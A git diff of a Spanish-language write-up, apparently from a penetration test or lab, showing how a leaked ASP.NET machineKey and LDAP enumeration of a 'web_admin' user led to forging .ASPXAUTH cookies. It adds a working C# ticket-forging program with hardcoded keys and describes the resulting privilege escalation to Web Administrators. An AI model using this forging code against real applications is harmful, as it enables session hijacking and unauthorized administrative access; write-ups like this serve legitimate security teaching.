@@ -827,13 +827,76 @@ El examen del archivo recuperado proporcionó información relevante sobre la ar
 
 <img src="assets/20.png">
 
-En determinadas implementaciones de ASP.NET, la configuración machineKey proporciona las claves empleadas en operaciones de validación criptográfica y protección de datos asociados al funcionamiento de la aplicación. En el contexto analizado, su exposición adquiría especial relevancia debido a la utilización de la cookie .ASPXAUTH como mecanismo de persistencia del estado autenticado. La disponibilidad del material criptográfico comprometía las garantías de integridad y autenticidad de los tickets de autenticación protegidos mediante dichas claves, abriendo la posibilidad de manipular su contenido y generar representaciones criptográficamente válidas bajo las condiciones de configuración identificadas.
+En determinadas implementaciones de ASP.NET, la configuración machineKey proporciona las claves empleadas en operaciones de validación criptográfica y protección de datos asociados al funcionamiento de la aplicación. En el contexto analizado, su exposición adquiría especial relevancia debido a la utilización de la cookie .ASPXAUTH como mecanismo de persistencia del estado autenticado. 
 
 <img src="assets/21.png">
 
-De forma complementaria, se profundizó en la enumeración de identidades y atributos del directorio aprovechando el acceso previamente obtenido mediante las credenciales de ken.w. Estas comprobaciones permitieron identificar la existencia del usuario web_admin, cuya denominación sugería una posible vinculación con funciones administrativas de la aplicación. Asimismo, la consulta del atributo LDAP department permitió recuperar el valor Web Administrator, aportando un indicio adicional sobre la existencia de una categoría funcional asociada a la administración del entorno web.
+La disponibilidad del material criptográfico comprometía las garantías de integridad y autenticidad de los tickets de autenticación protegidos mediante dichas claves, abriendo la posibilidad de manipular su contenido y generar representaciones criptográficamente válidas bajo las condiciones de configuración identificadas.
+
+<img src="assets/28.png">
+
+De forma complementaria, se profundizó en la enumeración de identidades y atributos del directorio aprovechando el acceso previamente obtenido mediante las credenciales de ken.w. Estas comprobaciones permitieron identificar la existencia del usuario web_admin, cuya denominación sugería una posible vinculación con funciones administrativas de la aplicación. 
+
+<img src="assets/22.png">
+
+Asimismo, la consulta del atributo LDAP department permitió recuperar el valor Web Administrator, aportando un indicio adicional sobre la existencia de una categoría funcional asociada a la administración del entorno web.
+
+<img src="assets/23.png">
 
 Aunque estos elementos no acreditaban por sí solos la pertenencia efectiva a un grupo privilegiado, proporcionaban referencias relevantes para interpretar la estructura de identidades y los posibles criterios de autorización utilizados por la aplicación.
 
-<img src="assets/28.png">
+La combinación de la información recuperada del directorio y la exposición de las claves criptográficas permitió orientar las siguientes comprobaciones hacia la integridad de los tickets de autenticación. Para ello, se recurrió a una utilidad desarrollada sobre .NET, diseñada para interpretar y descifrar tickets de Forms Authentication cuando se dispone del material criptográfico y de los parámetros de configuración correspondientes. 
+
+```csharp
+
+using System;
+using AspNetCore.LegacyAuthCookieCompat;
+
+namespace FormsEncryptor
+{
+    class Program
+    {
+        static void Main(string[] args)
+        {
+            string targetUser = "web_admin";
+            string decryptionKey="B26C371EA0A71FA5C3C9AB53A343E9B962CD947CD3EB5861EDAE4CCC6B019581";
+            string validationKey="EBF9076B4E3026BE6E3AD58FB72FF9FAD5F7134B42AC73822C5F3EE159F20214B73A80016F9DDB56BD194C268870845F7A60B39DEF96B553A022F1BA56A18B80";
+
+
+            var ticket = new FormsAuthenticationTicket(1,
+                   targetUser, //comment out if you want to change the username
+                   DateTime.Now,
+                   DateTime.Now.AddHours(24), // Add 120 minutes to expiry
+                   false,
+                   "web administrators",
+                   "/");
+
+            var legacyEncryptor = new  LegacyFormsAuthenticationTicketEncryptor(
+                HexUtils.HexToBinary(decryptionKey),
+                HexUtils.HexToBinary(validationKey),
+                ShaVersion.Sha256
+            );
+
+            string encTicket = legacyEncryptor.Encrypt(ticket);
+            Console.WriteLine(encTicket);
+        }
+    }
+}
+```
+
+Posteriormente, se compiló el componente FormsDecrypt.cs y se utilizó para analizar el contenido criptográfico de la cookie .ASPXAUTH obtenida durante la sesión autenticada. La operación permitió recuperar satisfactoriamente la información protegida por el mecanismo de autenticación, corroborando que las claves expuestas eran compatibles con los parámetros empleados por la aplicación para proteger sus tickets.
+
+<img src="assets/24.png">
+
+Este resultado representó una constatación de especial relevancia: el material criptográfico recuperado no constituía únicamente información de configuración sensible, sino que permitía intervenir sobre el mecanismo utilizado por la aplicación para verificar la autenticidad de las sesiones. 
+
+<img src="assets/25.png">
+
+En consecuencia, la exposición de dichas claves comprometía la confianza depositada en los tickets de autenticación y posibilitaba evaluar la generación de credenciales de sesión modificadas que fueran aceptadas por el servidor.
+
+<img src="assets/26.png">
+
+A partir de la información obtenida, se confeccionó un ticket de autenticación modificado, asociado a un contexto de identidad con privilegios superiores dentro de la aplicación. La sustitución de la cookie .ASPXAUTH de la sesión original por el nuevo valor provocó que el servidor reconociera la sesión bajo un contexto de autorización correspondiente al rol Web Administrators.
+
+<img src="assets/27.png">
 
